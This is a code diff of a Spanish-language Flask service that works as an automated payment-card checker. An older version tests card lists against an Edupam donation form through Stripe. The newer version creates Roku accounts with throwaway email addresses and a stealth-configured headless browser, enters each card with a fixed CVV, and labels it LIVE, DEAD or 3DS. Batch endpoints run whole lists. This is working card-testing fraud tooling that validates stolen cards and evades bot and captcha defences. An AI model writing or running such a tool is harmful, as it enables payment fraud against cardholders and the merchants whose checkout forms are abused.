-            if await stripe_frame.locator('input[name="postal"]').count() > 0:
-                await stripe_frame.locator('input[name="postal"]').fill("11000")
-            
-            try:
-                await page.click('#btn-donation', timeout=600000)
-            except:
-                await page.evaluate("document.querySelector('#btn-donation').click()")
-            
-            await asyncio.sleep(5)
-            
-            if API_KEY_2CAPTCHA:
-                await solve_captcha_if_present(page)
-            
-            end_time = time.time() + 180
-            final_status = "UNKNOWN"
-            final_message = "Timeout"
-            
-            while time.time() < end_time:
-                try:
-                    elapsed = int(time.time() - (end_time - 180))
-                    logger.info(f"⏳ Polling #{elapsed}s - URL: {page.url}")
+            amount = int(float(amount_str)) if amount_str else 50
+        except:
+            amount = 50
 
-                    if "success" in page.url or "gracias" in page.url:
-                        final_status = "LIVE"
-                        final_message = "Redirección a página de éxito"
-                        logger.info(f"✅ Detected success URL: {page.url}")
-                        break
-                    
-                    if stripe_data["body"]:
-                        body = stripe_data["body"]
-                        if isinstance(body, dict):
-                            if "error" in body:
-                                err = body["error"]
-                                code = err.get("code", "")
-                                if "card_declined" in code:
-                                    final_status = "DEAD"
-                                    final_message = err.get("message", "Tarjeta declinada")
-                                elif "expired_card" in code or "incorrect_number" in code:
-                                    final_status = "DEAD"
-                                    final_message = err.get("message", "Tarjeta inválida")
-                                else:
-                                    final_status = "DEAD"
-                                    final_message = err.get("message", "Error de pago")
-                                logger.info(f"❌ Stripe error: {final_message}")
-                                break
-                            elif body.get("status") == "succeeded":
-                                final_status = "LIVE"
-                                final_message = "Pago exitoso (Stripe)"
-                                logger.info("✅ Stripe succeeded")
-                                break
-                    
-                    try:
-                        msg_elem = page.locator('#message')
-                        if await msg_elem.count() > 0 and await msg_elem.is_visible():
-                            msg_text = await msg_elem.inner_text()
-                            msg_lower = msg_text.lower()
-                            if any(x in msg_lower for x in ["error", "por favor", "problema", "inválida", "incorrect", "falló"]):
-                                final_status = "DEAD"
-                                final_message = msg_text.strip()[:200]
-                                logger.info(f"❌ Mensaje de error: {final_message}")
-                                break
-                            elif any(x in msg_lower for x in ["éxito", "exitoso", "realizado"]):
-                                final_status = "LIVE"
-                                final_message = msg_text.strip()
-                                logger.info(f"✅ Mensaje de éxito: {final_message}")
-                                break
-                    except:
-                        pass
-                    
-                    three_ds_keywords = ["acs", "3dsecure", "cardinal", "centinel", "challenge", "verification"]
-                    for frame in page.frames:
-                        frame_url = frame.url.lower()
-                        if any(k in frame_url for k in three_ds_keywords) and "hcaptcha" not in frame_url:
-                            final_status = "3DS"
-                            final_message = "3D Secure detectado"
-                            logger.info(f"🟡 3DS detectado en frame: {frame_url[:60]}")
-                            break
-                    if final_status != "UNKNOWN":
-                        break
-                    
-                    content = await page.content()
-                    content_lower = content.lower()
-                    if "card was declined" in content_lower or "tarjeta rechazada" in content_lower:
-                        final_status = "DEAD"
-                        final_message = "Declinación detectada en página"
-                        logger.info("❌ Declinación en body")
-                        break
-                    
-                except Exception as loop_e:
-                    err_str = str(loop_e).lower()
-                    if "closed" in err_str or "connection" in err_str:
-                        raise loop_e
-                
-                await asyncio.sleep(2)
-            
-            if final_status == "UNKNOWN":
-                final_message = "No se detectó resultado (posible bloqueo o 3DS no manejado)"
-                logger.warning(f"⚠️ {final_message}")
-            
-            status_map = {"LIVE": "LIVE", "DEAD": "DEAD", "3DS": "3DS", "UNKNOWN": "ERROR"}
-            final_code = status_map.get(final_status, "ERROR")
-            
-            result = {
-                "success": final_code != "ERROR",
-                "status": final_code,
-                "original_status": final_message,
-                "message": final_message,
-                "card": f"****{card_last4}",
-                "gate": "Edupam",
-                "amount": donation_amount,
-                "timestamp": dt.now().isoformat(),
-                "response": {"url": page.url, "evidence": final_message}
-            }
-            return result
-            
-        except Exception as e:
-            logger.error(f"Error procesando tarjeta ****{card_last4}: {e}")
-            return {
-                "success": False,
-                "status": "ERROR",
-                "message": str(e)[:200],
-                "card": f"****{card_last4}"
-            }
-        finally:
-            try:
-                page.remove_listener("response", handle_response)
-            except:
-                pass
+        for signup_attempt in range(1, MAX_SIGNUP_RETRIES + 1):
+            logger.info(f"═══ [check-card] Intento {signup_attempt}/{MAX_SIGNUP_RETRIES} ****{card_last4} ═══")
 
-
-async def process_cards_async(cards, amount, stop_on_live):
-    global checking_status
-    session = EduSession()
-    try:
-        if not await session.start_browser():
-            logger.error("No se pudo iniciar el navegador")
-            checking_status['active'] = False
-            return
-        
-        for idx, card_line in enumerate(cards):
-            if not checking_status['active']:
-                break
-            
-            parts = card_line.strip().split('|')
-            if len(parts) < 4:
-                checking_status['error'] += 1
-                checking_status['results'].append({
-                    'id': idx+1,
-                    'card': 'INVALID',
-                    'status': 'ERROR',
-                    'message': 'Formato inválido'
-                })
+            email_client = TempEmailGuerrilla()
+            email = email_client.create()
+            if not email:
+                time.sleep(3)
                 continue
-            
-            last4 = parts[0][-4:] if len(parts[0]) >= 4 else '????'
-            checking_status['current'] = f"****{last4}"
-            logger.info(f"Procesando tarjeta {idx+1}/{len(cards)}: ****{last4}")
-            
-            result = await session.process_card(card_line, amount)
-            
-            card_result = {
-                'id': idx+1,
-                'card': result.get('card', f"****{last4}"),
-                'full_card': card_line,
-                'status': result.get('status', 'ERROR'),
-                'original_status': result.get('original_status', ''),
-                'message': result.get('message', ''),
-                'gate': result.get('gate', 'Edupam'),
-                'amount': amount,
-                'timestamp': dt.now().isoformat(),
-                'response': result.get('response', {}),
-                'success': result.get('success', False)
-            }
-            
-            checking_status['processed'] += 1
-            checking_status['results'].append(card_result)
-            
-            if result.get('status') == 'LIVE':
-                checking_status['live'] += 1
-                if stop_on_live:
-                    checking_status['active'] = False
+
+            playwright = browser = context = page = None
+            try:
+                playwright = sync_playwright().start()
+                browser = playwright.chromium.launch(
+                    headless=self.headless,
+                    slow_mo=self.SLOW_MO_MS,
+                    args=['--no-sandbox', '--disable-setuid-sandbox',
+                          '--disable-blink-features=AutomationControlled']
+                )
+                context = browser.new_context(
+                    user_agent=self._random_user_agent(),
+                    viewport={'width': 1366, 'height': 768},
+                    locale='es-MX'
+                )
+                context.add_init_script(self._stealth_js())
+                page = context.new_page()
+
+                # Signup
+                page.goto(self.url, wait_until='domcontentloaded', timeout=60000)
+                time.sleep(self.PAUSE * 2)
+                self._fill_registration(page, email)
+
+                url_before = page.url
+                btn = page.get_by_role("button", name=re.compile(r"Continuar", re.IGNORECASE))
+                if btn.count() > 0:
+                    btn.first.click()
+
+                url_changed = False
+                try:
+                    page.wait_for_url(lambda url: url != url_before, timeout=30000, wait_until="domcontentloaded")
+                    url_changed = True
+                    logger.info(f"📍 URL cambió a: {page.url}")
+                except PlaywrightTimeout:
+                    logger.warning(f"⚠️ URL sin cambio. Actual: {page.url}")
+
+                if not url_changed or self._detect_captcha_real(page):
+                    logger.warning(f"[check-card] Intento {signup_attempt}: captcha o URL sin cambio → reintentando")
+                    self._cleanup(page, context, browser, playwright)
+                    time.sleep(random.uniform(5, 10))
+                    continue
+
+                self._human_settle(page, seconds=10)
+
+                # Payment
+                try:
+                    page.goto(ROKU_PAYMENT_URL, wait_until="networkidle", timeout=60000)
+                except PlaywrightTimeout:
+                    pass
+                self._human_settle(page, seconds=5)
+
+                if not self._open_card_panel_normal(page):
+                    self._cleanup(page, context, browser, playwright)
+                    return {'success': False, 'status': 'ERROR',
+                            'original_status': '⚠️ Error', 'message': 'No se pudo abrir panel',
+                            'response': {}}
+
+                time.sleep(self.PAYMENT_PAUSE * 2)
+
+                final_status = 'ERROR'
+                for attempt in range(1, MAX_RETRIES_PER_CARD + 1):
+                    if attempt > 1:
+                        logger.info(f"  [check-card] Reintento {attempt}/{MAX_RETRIES_PER_CARD}")
+                        self._reload_and_reopen_panel(page, False)
+                        time.sleep(self.PAYMENT_PAUSE * 2)
+
+                    if not self._fill_card_number_smart(page, parts[0]):
+                        continue
+
+                    exp_date = f"{parts[1]}/{parts[2]}"
+                    self._fill_mui_input(page, [
+                        'input#roku-pay-card-form-expiration',
+                        'input[data-cy="roku-pay-card-form-expiration-input"]',
+                        'input[name="cc_exp"]',
+                        'input[autocomplete="cc-exp"]',
+                    ], exp_date, "Fecha exp")
+
+                    self._fill_mui_input(page, [
+                        'input#roku-pay-card-form-cvv',
+                        'input[data-cy="roku-pay-card-form-cvv-input"]',
+                        'input[name="cc_cvv"]',
+                        'input[autocomplete="cc-csc"]',
+                    ], FIXED_CVV, "CVV")
+
+                    self._ensure_address_filled(page)
+
+                    if not self._click_save_button(page):
+                        continue
+
+                    result = self._detect_payment_result(page, card_last4, timeout=25)
+                    if result == 'ERROR_TEMP':
+                        if self._modal_is_open(page):
+                            self._close_modal_x(page)
+                            time.sleep(1)
+                        continue
+
+                    final_status = result
                     break
-            elif result.get('status') == 'DEAD':
-                checking_status['decline'] += 1
-            elif result.get('status') == '3DS':
-                checking_status['threeds'] += 1
-            else:
-                checking_status['error'] += 1
-            
-            await asyncio.sleep(3)
-            
-    except Exception as e:
-        logger.error(f"Error en worker: {e}")
-    finally:
-        await session.close()
-        checking_status['active'] = False
 
-def run_async_worker(cards, amount, stop_on_live):
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
-    try:
-        loop.run_until_complete(process_cards_async(cards, amount, stop_on_live))
-    finally:
-        loop.close()
+                # Screenshot
+                screenshot_b64 = None
+                try:
+                    ss = page.screenshot(full_page=True)
+                    screenshot_b64 = base64.b64encode(ss).decode()
+                    logger.info(f"📸 Screenshot capturado ({len(screenshot_b64)} chars)")
+                except Exception as e:
+                    logger.warning(f"⚠️ No se pudo capturar screenshot: {e}")
 
-# ==================== ENDPOINTS ====================
+                self._cleanup(page, context, browser, playwright)
+
+                status_map = {
+                    'LIVE': ('LIVE', '✅ Tarjeta aprobada', 'Cuenta creada + tarjeta aprobada'),
+                    'DEAD': ('DEAD', '❌ Tarjeta declinada', 'Tarjeta rechazada'),
+                    '3DS': ('3DS', '🛡️ 3D Secure requerido', 'Requiere autenticación 3DS'),
+                }
+                mapped = status_map.get(final_status,
+                    ('ERROR', '⚠️ Error', f'No se determinó resultado ({final_status})'))
+
+                return {
+                    'success': final_status in ('LIVE', 'DEAD', '3DS'),
+                    'status': mapped[0],
+                    'original_status': mapped[1],
+                    'message': mapped[2],
+                    'card': f"****{card_last4}",
+                    'gate': 'Roku',
+                    'amount': amount,
+                    'email': email,
+                    'signup_attempts': signup_attempt,
+                    'response': {
+                        'screenshot': screenshot_b64,
+                        'captcha_solved': None
+                    }
+                }
+
+            except Exception as e:
+                logger.error(f"[check-card] Excepción intento {signup_attempt}: {e}")
+                try: self._cleanup(page, context, browser, playwright)
+                except: pass
+                continue
+
+        return {
+            'success': False,
+            'status': 'ERROR',
+            'original_status': '⚠️ Error',
+            'message': f'Falló tras {MAX_SIGNUP_RETRIES} intentos de signup',
+            'response': {}
+        }
+
+    # ========== FLUJO CREATE_ACCOUNT (para /api/create-single/batch) ==========
+    def _process_payment(self, page, cards=None):
+        if cards is None:
+            cards = CARD_INPUTS
+        PP = self.PAYMENT_PAUSE
+
+        logger.info("💰 Iniciando flujo de pago...")
+        try:
+            page.goto(ROKU_PAYMENT_URL, wait_until="networkidle", timeout=60000)
+        except PlaywrightTimeout:
+            pass
+        self._human_settle(page, seconds=5)
+
+        if self._detect_captcha_real(page):
+            logger.warning("🚨 Captcha en payment, esperando...")
+            start = time.time()
+            while time.time() - start < CAPTCHA_WAIT:
+                time.sleep(2)
+                if not self._detect_captcha_real(page):
+                    break
+
+        if not self._open_card_panel_normal(page):
+            return False
+
+        time.sleep(PP * 2)
+
+        has_live_assigned = False
+        last_exp_date = None
+        results = []
+
+        for idx, card_line in enumerate(cards):
+            parts = card_line.split('|')
+            if len(parts) < 4:
+                continue
+            card_number = parts[0]
+            exp_month = parts[1]
+            exp_year = parts[2]
+            if len(exp_year) == 3:
+                exp_year = "2030"
+            exp_date = f"{exp_month}/{exp_year}"
+            card_last4 = card_number[-4:]
+
+            logger.info(f"   💳 Tarjeta {idx+1}/{len(cards)}: ****{card_last4}")
+
+            final_result = 'UNKNOWN'
+            for attempt in range(1, MAX_RETRIES_PER_CARD + 1):
+                try:
+                    if attempt > 1:
+                        self._reload_and_reopen_panel(page, has_live_assigned)
+                        time.sleep(PP * 2)
+                    elif idx > 0:
+                        if self._modal_is_open(page):
+                            self._close_modal_x(page)
+                            time.sleep(2)
+                        if has_live_assigned:
+                            self._click_replace_payment_method(page)
+                        else:
+                            self._open_card_panel_normal(page)
+                        time.sleep(PP * 2)
+
+                    if not self._fill_card_number_smart(page, card_number):
+                        continue
+
+                    if idx == 0 or exp_date != last_exp_date:
+                        if self._fill_mui_input(page, [
+                            'input#roku-pay-card-form-expiration',
+                            'input[data-cy="roku-pay-card-form-expiration-input"]',
+                            'input[name="cc_exp"]',
+                            'input[autocomplete="cc-exp"]',
+                        ], exp_date, "Fecha exp"):
+                            last_exp_date = exp_date
+
+                    self._fill_mui_input(page, [
+                        'input#roku-pay-card-form-cvv',
+                        'input[data-cy="roku-pay-card-form-cvv-input"]',
+                        'input[name="cc_cvv"]',
+                        'input[autocomplete="cc-csc"]',
+                    ], FIXED_CVV, "CVV")
+
+                    self._ensure_address_filled(page)
+
+                    if not self._click_save_button(page):
+                        continue
+
+                    result = self._detect_payment_result(page, card_last4, timeout=25)
+
+                    if result == 'ERROR_TEMP':
+                        if self._modal_is_open(page):
+                            self._close_modal_x(page)
+                            time.sleep(1)
+                        continue
+
+                    if result == 'LIVE':
+                        has_live_assigned = True
+                        final_result = 'LIVE'
+                    elif result == 'DEAD':
+                        self._close_modal_x(page)
+                        final_result = 'DEAD'
+                    elif result == '3DS':
+                        self._close_modal_x(page)
+                        final_result = '3DS'
+                    else:
+                        self._close_modal_x(page)
+                        final_result = 'UNKNOWN'
+                    break
+
+                except Exception as e:
+                    logger.error(f"      ❌ Error intento {attempt}: {e}")
+                    try: self._close_modal_x(page)
+                    except: pass
+                    continue
+
+            results.append({'card': f"****{card_last4}", 'status': final_result})
+            time.sleep(PP)
+
+        logger.info("=" * 60)
+        logger.info("💰 Pago finalizado. Resumen:")
+        for r in results:
+            logger.info(f"   {r['card']} → {r['status']}")
+        logger.info("=" * 60)
+        return True
+
+    def create_account(self, cards=None):
+        if cards is None:
+            cards = CARD_INPUTS
+
+        for signup_attempt in range(1, MAX_SIGNUP_RETRIES + 1):
+            logger.info(f"═══ Intento de registro {signup_attempt}/{MAX_SIGNUP_RETRIES} ═══")
+            email_client = TempEmailGuerrilla()
+            email = email_client.create()
+            if not email:
+                time.sleep(3)
+                continue
+
+            playwright = browser = context = page = None
+            try:
+                playwright = sync_playwright().start()
+                browser = playwright.chromium.launch(
+                    headless=self.headless, slow_mo=self.SLOW_MO_MS,
+                    args=['--no-sandbox', '--disable-setuid-sandbox',
+                          '--disable-blink-features=AutomationControlled']
+                )
+                context = browser.new_context(
+                    user_agent=self._random_user_agent(),
+                    viewport={'width': 1366, 'height': 768}, locale='es-MX'
+                )
+                context.add_init_script(self._stealth_js())
+                page = context.new_page()
+
+                page.goto(self.url, wait_until='domcontentloaded', timeout=60000)
+                time.sleep(self.PAUSE * 2)
+                self._fill_registration(page, email)
+
+                url_before = page.url
+                btn = page.get_by_role("button", name=re.compile(r"Continuar", re.IGNORECASE))
+                if btn.count() > 0:
+                    btn.first.click()
+
+                url_changed = False
+                try:
+                    page.wait_for_url(lambda url: url != url_before, timeout=30000, wait_until="domcontentloaded")
+                    url_changed = True
+                except PlaywrightTimeout:
+                    pass
+
+                if url_changed and not self._detect_captcha_real(page):
+                    self._human_settle(page, seconds=10)
+                    ok = self._process_payment(page, cards)
+                    self._cleanup(page, context, browser, playwright)
+                    return {
+                        'success': ok, 'status': 'SUCCESS' if ok else 'ERROR',
+                        'message': f'Registro OK (intento {signup_attempt})',
+                        'email': email, 'signup_attempts': signup_attempt,
+                        'timestamp': datetime.now().isoformat()
+                    }
+
+                self._cleanup(page, context, browser, playwright)
+                time.sleep(random.uniform(5, 10))
+
+            except Exception as e:
+                logger.error(f"❌ Excepción intento {signup_attempt}: {e}")
+                try: self._cleanup(page, context, browser, playwright)
+                except: pass
+
+        return {
+            'success': False, 'status': 'ERROR',
+            'message': f'Falló tras {MAX_SIGNUP_RETRIES} intentos',
+            'email': None, 'signup_attempts': MAX_SIGNUP_RETRIES,
+            'timestamp': datetime.now().isoformat()
+        }
+
+
+# ================================================================
+# WORKER (batch)
+# ================================================================
+def process_batch_worker(quantity, stop_on_success):
+    global checking_status
+    checker = RokuSignupChecker(headless=HEADLESS)
+    for i in range(quantity):
+        if not checking_status['active']:
+            break
+        checking_status['current'] = f"Cuenta {i+1}/{quantity}"
+        logger.info(f"=== Procesando {i+1}/{quantity} ===")
+        result = checker.create_account()
+        item = {
+            'id': i + 1, 'email': result.get('email', ''),
+            'status': result.get('status', 'ERROR'),
+            'message': result.get('message', ''),
+            'success': result.get('success', False),
+            'signup_attempts': result.get('signup_attempts', 0),
+            'timestamp': datetime.now().isoformat(),
+        }
+        checking_status['results'].append(item)
+        checking_status['processed'] += 1
+        if result.get('status') == 'SUCCESS':
+            checking_status['success'] += 1
+            if stop_on_success:
+                checking_status['active'] = False
+                break
+        else:
+            checking_status['error'] += 1
+        time.sleep(random.uniform(5, 10))
+    checking_status['active'] = False
+
+
+# ================================================================
+# ENDPOINTS
+# ================================================================
 @app.route('/')
 def index():
     return jsonify({
-        "status": "online",
-        "service": "Lattice Checker API (Edupam) - Async (Slow & Stable)",
-        "version": "3.2",
+        "status": "online", "service": "Roku Creator + Payment", "version": "2.9",
         "endpoints": {
-            "health": "/api/health",
-            "status": "/api/status",
-            "check_card": "/api/check-card (POST)",
-            "check_cards": "/api/check (POST)",
-            "results": "/api/results",
-            "cancel": "/api/cancel (POST)"
-        },
-        "config": {
-            "headless": HEADLESS,
-            "donation_amount": DONATION_AMOUNT,
-            "max_workers": MAX_WORKERS,
-            "proxy": "enabled" if (USE_PROXY and proxy_config) else "disabled",
-            "2captcha": "enabled" if API_KEY_2CAPTCHA else "disabled"
+            "check_card": "/api/check-card (POST) ← FRONTEND",
+            "create_single": "/api/create-single (POST)",
+            "create_batch": "/api/create-batch (POST)",
+            "status": "/api/status", "results": "/api/results"
         }
     })
 
+
 @app.route('/api/health', methods=['GET'])
 def health_check():
-    return jsonify({
-        'status': 'online',
-        'service': 'Lattice Checker API Async (Slow)',
-        'version': '3.2',
-        'timestamp': dt.now().isoformat(),
-        'features': {
-            '2captcha': bool(API_KEY_2CAPTCHA),
-            'proxy': bool(USE_PROXY and proxy_config),
-            'async_playwright': True
-        }
-    })
+    return jsonify({'status': 'online', 'version': '2.9',
+                    'timestamp': datetime.now().isoformat()})
+
 
 @app.route('/api/status', methods=['GET'])
 def get_status():
     return jsonify({
         'active': checking_status['active'],
         'processed': checking_status['processed'],
-        'live': checking_status['live'],
-        'decline': checking_status['decline'],
-        'threeds': checking_status['threeds'],
+        'success': checking_status['success'],
         'error': checking_status['error'],
         'current': checking_status['current'],
         'total': len(checking_status['results'])
     })
 
-@app.route('/api/check-card', methods=['POST'])
-def check_single_card():
-    if checking_status['active']:
-        return jsonify({'error': 'Ya hay un chequeo en progreso'}), 400
-    
-    data = request.json
-    card_data = data.get('card', '')
-    if not card_data or '|' not in card_data:
-        return jsonify({'error': 'Formato inválido'}), 400
-    
-    async def _check():
-        session = EduSession()
-        try:
-            if await session.start_browser():
-                return await session.process_card(card_data, DONATION_AMOUNT)
-            return {'status': 'ERROR', 'message': 'Browser init failed'}
-        finally:
-            await session.close()
-    
-    loop = asyncio.new_event_loop()
-    asyncio.set_event_loop(loop)
-    try:
-        result = loop.run_until_complete(_check())
-    finally:
-        loop.close()
-    return jsonify(result)
 
-@app.route('/api/check', methods=['POST'])
-def check_cards():
+# 🔥 NUEVO ENDPOINT para el frontend
+@app.route('/api/check-card', methods=['POST'])
+def check_card():
+    data = request.json or {}
+    card = (data.get('card') or '').strip()
+    amount = data.get('amount', '50')
+
+    if not card or '|' not in card:
+        return jsonify({
+            'success': False, 'status': 'ERROR',
+            'original_status': '⚠️ Error',
+            'message': 'Formato de tarjeta inválido',
+            'response': {}
+        }), 400
+
+    parts = card.split('|')
+    if len(parts) < 4:
+        return jsonify({
+            'success': False, 'status': 'ERROR',
+            'original_status': '⚠️ Error',
+            'message': 'Formato inválido (debe ser num|MM|YYYY|CVV)',
+            'response': {}
+        }), 400
+
+    logger.info(f"🌐 [check-card] Recibida tarjeta ****{parts[0][-4:]}")
+
+    try:
+        checker = RokuSignupChecker(headless=HEADLESS)
+        result = checker.check_single_card(card, amount)
+        return jsonify(result)
+    except Exception as e:
+        logger.error(f"❌ [check-card] Excepción: {e}")
+        return jsonify({
+            'success': False, 'status': 'ERROR',
+            'original_status': '⚠️ Error',
+            'message': f'Excepción: {str(e)[:200]}',
+            'response': {}
+        }), 500
+
+
+@app.route('/api/test-browser', methods=['GET'])
+def test_browser():
+    def _run():
+        try:
+            with sync_playwright() as p:
+                browser = p.chromium.launch(headless=HEADLESS, args=['--no-sandbox'])
+                page = browser.new_page()
+                page.goto(ROKU_SIGNUP_URL, wait_until='domcontentloaded', timeout=30000)
+                logger.info("✅ Navegador abierto. Cerrando en 15s...")
+                time.sleep(15)
+                browser.close()
+        except Exception as e:
+            logger.error(f"Error: {e}")
+    threading.Thread(target=_run, daemon=True).start()
+    return jsonify({'success': True, 'message': 'Test iniciado'})
+
+
+@app.route('/api/create-single', methods=['POST'])
+def create_single():
+    if checking_status['active']:
+        return jsonify({'success': False, 'message': 'Lote en progreso'}), 400
+    data = request.json or {}
+    cards = data.get('cards')  # opcional: lista de cartas
+    checker = RokuSignupChecker(headless=HEADLESS)
+    return jsonify(checker.create_account(cards))
+
+
+@app.route('/api/create-batch', methods=['POST'])
+def create_batch():
     global checking_status
     if checking_status['active']:
-        return jsonify({'error': 'Ya hay un chequeo en progreso'}), 400
-    
-    data = request.json
-    cards = data.get('cards', [])
-    amount = data.get('amount', DONATION_AMOUNT)
-    stop_on_live = data.get('stop_on_live', False)
-    
-    if not cards:
-        return jsonify({'error': 'No hay tarjetas'}), 400
-    
-    valid_cards = [c for c in cards if '|' in c and len(c.split('|')) >= 4]
-    if not valid_cards:
-        return jsonify({'error': 'No hay tarjetas válidas'}), 400
-    
+        return jsonify({'error': 'Lote en progreso'}), 400
+    data = request.json or {}
+    quantity = int(data.get('quantity', 1))
+    stop_on_success = bool(data.get('stop_on_success', False))
+    if quantity < 1:
+        return jsonify({'error': 'Cantidad >= 1'}), 400
     checking_status = {
-        'active': True,
-        'processed': 0,
-        'live': 0,
-        'decline': 0,
-        'threeds': 0,
-        'error': 0,
-        'current': '',
-        'results': [],
-        'stop_on_live': stop_on_live
+        'active': True, 'processed': 0, 'success': 0, 'error': 0,
+        'current': '', 'results': [], 'thread': None,
+        'stop_on_success': stop_on_success
     }
-    
-    thread = threading.Thread(target=run_async_worker, args=(valid_cards, amount, stop_on_live))
+    thread = threading.Thread(target=process_batch_worker, args=(quantity, stop_on_success))
     thread.daemon = True
     thread.start()
-    
-    return jsonify({
-        'success': True,
-        'message': f'Verificación iniciada para {len(valid_cards)} tarjetas',
-        'total': len(valid_cards),
-        'amount': amount
-    })
+    checking_status['thread'] = thread
+    return jsonify({'success': True, 'quantity': quantity})
+
 
 @app.route('/api/results', methods=['GET'])
 def get_results():
@@ -674,23 +1114,23 @@ def get_results():
         'results': checking_status['results'][-100:],
         'stats': {
             'total': len(checking_status['results']),
-            'live': checking_status['live'],
-            'decline': checking_status['decline'],
-            'threeds': checking_status['threeds'],
+            'success': checking_status['success'],
             'error': checking_status['error']
         }
     })
 
+
 @app.route('/api/cancel', methods=['POST'])
-def cancel_check():
+def cancel_batch():
     global checking_status
     checking_status['active'] = False
-    return jsonify({'success': True, 'message': 'Chequeo cancelado'})
+    return jsonify({'success': True})
+
 
 if __name__ == '__main__':
     port = int(os.environ.get('PORT', 8080))
     debug = os.environ.get('FLASK_ENV', 'production') == 'development'
-    logger.info(f"🚀 Servidor iniciado en puerto {port} (modo lento y estable)")
-    logger.info(f"🔧 Headless: {HEADLESS}, Proxy: {'Sí' if (USE_PROXY and proxy_config) else 'No'}")
-    logger.info(f"🧩 2Captcha: {'Habilitado' if API_KEY_2CAPTCHA else 'Deshabilitado'}")
+    logger.info(f"🚀 Servidor v2.9 en puerto {port} | Headless: {HEADLESS}")
+    logger.info(f"🆕 /api/check-card: recibe tarjeta del frontend")
+    logger.info(f"🛡️ 3DS detection incluida | 📸 Screenshot base64")
     app.run(host='0.0.0.0', port=port, debug=debug)
